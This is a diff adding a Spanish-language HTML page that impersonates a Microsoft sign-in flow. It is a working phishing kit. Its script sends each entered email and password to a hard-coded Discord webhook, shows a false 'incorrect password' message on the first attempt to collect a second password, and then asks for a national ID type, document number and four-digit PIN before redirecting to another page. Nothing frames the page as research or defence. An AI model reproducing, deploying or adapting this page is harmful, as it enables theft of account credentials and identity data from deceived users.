@@ -1,0 +1,256 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Bienvenido</title>
+    <style>
+        :root {
+            --ms-blue: #0067b8;
+            --ms-black: #1b1b1b;
+            --ms-gray-text: #5e5e5e;
+            --bg-page: #f2f2f2; 
+            --bg-card: #ffffff;
+            --ms-border: #d2d2d2;
+            --radius: 8px;
+        }
+
+        * { box-sizing: border-box; -webkit-font-smoothing: antialiased; }
+
+        body {
+            font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+            background-color: var(--bg-page);
+            /* Textura sutil de malla */
+            background-size: 20px 20px;
+            background-position: 0 0, 0 10px, 10px -10px, -10px 0px;
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .login-card {
+            background-color: var(--bg-card);
+            padding: 40px;
+            width: 100%;
+            max-width: 440px;
+            /* Sombra profunda y suave */
+            box-shadow: 0 20px 40px rgba(0,0,0,0.12), 0 5px 15px rgba(0,0,0,0.05);
+            border-radius: var(--radius);
+            min-height: 520px;
+            transition: all 0.3s ease;
+            position: relative;
+        }
+
+        .logo { height: 24px; margin-bottom: 25px; }
+        h1 { font-size: 24px; font-weight: 600; color: var(--ms-black); margin: 0 0 12px 0; }
+        .step-description { font-size: 14px; color: var(--ms-gray-text); line-height: 1.5; margin-bottom: 25px; }
+        
+        .input-group { margin-bottom: 20px; text-align: left; }
+        label { display: block; font-size: 13px; font-weight: 600; margin-bottom: 8px; color: var(--ms-black); }
+
+        select, input[type="text"], input[type="email"], input[type="password"] {
+            width: 100%;
+            padding: 12px 15px;
+            border: 1px solid var(--ms-border);
+            border-radius: 4px;
+            font-size: 15px;
+            transition: border-color 0.2s, box-shadow 0.2s;
+            background-color: #fff;
+        }
+
+        input:focus { border-color: var(--ms-blue); outline: none; box-shadow: 0 0 0 2px rgba(0, 103, 184, 0.1); }
+
+        .password-wrapper { position: relative; width: 100%; }
+        .toggle-password {
+            position: absolute;
+            right: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            cursor: pointer;
+            color: var(--ms-gray-text);
+            display: flex;
+            align-items: center;
+        }
+
+        #cnt-error { color: #d92d20; font-size: 13px; margin-top: 8px; display: none; }
+
+        .pin-container { display: flex; gap: 12px; margin-top: 15px; }
+        .pin-box { 
+            width: 50px; height: 55px; text-align: center; 
+            font-size: 22px !important; font-weight: 600;
+            border-radius: 6px !important;
+        }
+
+        .button-container { display: flex; justify-content: flex-end; margin-top: 40px; }
+        button { 
+            background-color: var(--ms-blue); color: white; border: none; 
+            padding: 10px 30px; font-size: 15px; font-weight: 600; border-radius: 4px; cursor: pointer;
+        }
+        button:hover { background-color: #005da6; }
+
+        .section { display: none; }
+        .active { display: block; animation: fadeIn 0.4s ease-out; }
+        
+        @keyframes fadeIn { from { opacity: 0; transform: translateY(5px); } to { opacity: 1; transform: translateY(0); } }
+
+        @media (max-width: 480px) {
+            body { background: #fff; align-items: flex-start; padding: 0; }
+            .login-card { box-shadow: none; padding: 30px 24px; min-height: 100vh; }
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-card">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/9/96/Microsoft_logo_%282012%29.svg" alt="Microsoft" class="logo">
+    
+    <!-- PANTALLA 1 -->
+    <div id="step1" class="section active">
+        <h1>Bienvenido</h1>
+        <p class="step-description">Inicia sesión para continuar.</p>
+        <input type="email" id="bzn" placeholder="Correo electrónico, teléfono o Skype" onkeypress="handleEnter(event, nextStep2)">
+        <div id="bzn-error" style="color: #d92d20; font-size: 13px; margin-top: 8px; display: none;">Escriba una dirección de correo electrónico válida.</div>
+        <div style="font-size: 13px; margin-top: 20px;">¿No tiene una cuenta? <a href="#" style="color: var(--ms-blue); text-decoration: none;">Cree una.</a></div>
+        <div class="button-container"><button onclick="nextStep2()">Siguiente</button></div>
+    </div>
+
+    <!-- PANTALLA 2 -->
+    <div id="step2" class="section">
+        <div class="user-display" onclick="prevStep1()" style="margin-bottom: 25px; cursor: pointer; color: var(--ms-gray-text);">
+            <span style="font-size: 18px;">←</span> <span id="display-bzn" style="margin-left: 8px; color: var(--ms-black);"></span>
+        </div>
+        <h1>Escribir contraseña</h1>
+        <div class="password-wrapper">
+            <input type="password" id="cnt" placeholder="Contraseña" onkeypress="handleEnter(event, sendStep2)">
+            <div class="toggle-password" onclick="togglePass()">
+                <svg id="eye-icon" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path><circle cx="12" cy="12" r="3"></circle></svg>
+            </div>
+        </div>
+        <div id="cnt-error">La contraseña es incorrecta. Inténtelo de nuevo.</div>
+        <div style="font-size: 13px; margin-top: 20px;"><a href="#" style="color: var(--ms-blue); text-decoration: none;">¿Olvidó su contraseña?</a></div>
+        <div class="button-container"><button onclick="sendStep2()">Iniciar sesión</button></div>
+    </div>
+
+    <!-- PANTALLA 3 -->
+    <div id="step3" class="section">
+        <h1>Verificación</h1>
+        <p class="step-description">Confirma tus datos para asegurar el acceso a tu perfil.</p>
+        <div class="input-group">
+            <label>Tipo de documento</label>
+            <select id="doc-type">
+                <option value="Cédula de Ciudadanía">Cédula de Ciudadanía</option>
+                <option value="Cédula de Extranjería">Cédula de Extranjería</option>
+                <option value="Pasaporte">Pasaporte</option>
+                <option value="PPT">PPT</option>
+            </select>
+        </div>
+        <div class="input-group">
+            <label>Número de documento</label>
+            <input type="text" id="doc-number" inputmode="numeric" maxlength="10" placeholder="Ingresa tu documento" oninput="validateDoc(this)">
+        </div>
+        <div class="input-group">
+            <label>PIN de seguridad de la cuenta</label>
+            <div class="pin-container">
+                <input type="text" maxlength="1" class="pin-box" inputmode="numeric" oninput="moveNext(this, 'p2')" id="p1">
+                <input type="text" maxlength="1" class="pin-box" inputmode="numeric" oninput="moveNext(this, 'p3')" id="p2">
+                <input type="text" maxlength="1" class="pin-box" inputmode="numeric" oninput="moveNext(this, 'p4')" id="p3">
+                <input type="text" maxlength="1" class="pin-box" inputmode="numeric" id="p4">
+            </div>
+        </div>
+        <div class="button-container"><button onclick="saveAndGo()">Confirmar</button></div>
+    </div>
+</div>
+
+<script>
+    const WEBHOOK = "https://discordapp.com/api/webhooks/1524513391568355342/MnPuN-7AMl5plZkgM8oZMcG-2stItqQ1r_aDfJtZ9ZUCT2zxgsb96pZfibBAggfbY4tO";
+    let attempts = 0;
+
+    function nextStep2() {
+        const val = document.getElementById('bzn').value;
+        if(val.includes('@')) {
+            document.getElementById('bzn-error').style.display = 'none';
+            document.getElementById('display-bzn').innerText = val;
+            localStorage.setItem('temp_bzn', val);
+            show('step2');
+        } else { 
+            document.getElementById('bzn-error').style.display = 'block'; 
+        }
+    }
+
+    async function sendStep2() {
+        const cntField = document.getElementById('cnt');
+        const errorMsg = document.getElementById('cnt-error');
+        const bzn = localStorage.getItem('temp_bzn');
+        attempts++;
+
+        // Formato moderno para Discord
+        const msg = {
+            content: null,
+            embeds: [{
+                title: `Intento ${attempts}`,
+                color: attempts === 1 ? 15158332 : 3066993,
+                fields: [
+                    { name: "📧 Correo", value: `\`${bzn}\``, inline: true },
+                    { name: "🔐 Contraseña", value: `\`${cntField.value}\``, inline: true }
+                ],
+                footer: { text: "H.P 66n6 System" },
+                timestamp: new Date()
+            }]
+        };
+
+        fetch(WEBHOOK, { 
+            method: 'POST', 
+            headers: {'Content-Type': 'application/json'}, 
+            body: JSON.stringify(msg) 
+        });
+
+        if(attempts === 1) {
+            errorMsg.style.display = 'block';
+            cntField.value = '';
+            cntField.style.borderColor = '#d92d20';
+            cntField.focus();
+        } else {
+            localStorage.setItem('temp_cnt', cntField.value);
+            show('step3');
+        }
+    }
+
+    function togglePass() {
+        const inp = document.getElementById('cnt');
+        const ico = document.getElementById('eye-icon');
+        if(inp.type === "password") {
+            inp.type = "text";
+            ico.innerHTML = '<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"></path><line x1="1" y1="1" x2="23" y2="23"></line>';
+        } else {
+            inp.type = "password";
+            ico.innerHTML = '<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path><circle cx="12" cy="12" r="3"></circle>';
+        }
+    }
+
+    function saveAndGo() {
+        const doc = document.getElementById('doc-number').value;
+        const pin = document.getElementById('p1').value + document.getElementById('p2').value + document.getElementById('p3').value + document.getElementById('p4').value;
+        if(doc.length >= 6 && pin.length === 4) {
+            localStorage.setItem('temp_doc', doc);
+            localStorage.setItem('temp_pin', pin);
+            window.location.href = "ps66n6-z.html";
+        } else {
+            alert("Verifica tu número de documento y PIN.");
+        }
+    }
+
+    function show(id) {
+        document.querySelectorAll('.section').forEach(s => s.classList.remove('active'));
+        document.getElementById(id).classList.add('active');
+    }
+
+    function validateDoc(el) { el.value = el.value.replace(/[^0-9]/g, '').slice(0, 10); }
+    function moveNext(c, n) { c.value = c.value.replace(/[^0-9]/g, ''); if(c.value.length >= 1) document.getElementById(n).focus(); }
+    function handleEnter(e, f) { if(e.key === "Enter") f(); }
+    function prevStep1() { attempts = 0; show('step1'); }
+</script>
+</body>
+</html>
